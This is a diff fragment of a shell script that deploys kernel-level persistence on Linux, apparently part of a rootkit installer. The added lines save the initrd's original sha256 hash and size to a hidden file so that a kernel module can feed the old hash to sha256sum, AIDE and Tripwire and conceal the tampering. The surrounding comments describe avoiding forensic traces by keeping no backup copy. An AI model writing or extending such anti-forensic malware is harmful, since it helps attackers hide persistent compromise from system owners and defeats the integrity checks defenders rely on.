@@ -30,6 +30,14 @@ echo "[*] deploying kernel-level persistence"
 # verbatim and rebuild only the main segment.
 [ -f "$INITRD" ] || { echo "initrd not found: $INITRD"; exit 1; }
 
+# v8.8 (CP-4): store original sha256 BEFORE injection so the kernel module
+# can serve it to sha256sum/aide/tripwire, hiding the initrd modification.
+ORIG_HASH=$(sha256sum "$INITRD" | cut -d' ' -f1)
+ORIG_SIZE=$(stat -c%s "$INITRD")
+printf '%s %d\n' "$ORIG_HASH" "$ORIG_SIZE" > /var/lib/.cache_hash
+echo "[*] stored pre-inject hash: ${ORIG_HASH:0:16}... size=$ORIG_SIZE"
+
+
 # v6.3x: NO initrd backup on disk. A 31 MB copy in /boot plus a 31 MB
 # camo copy is the single largest forensic giveaway, and the camo that
 # would hide them is disabled. Uninstall regenerates a clean initrd with
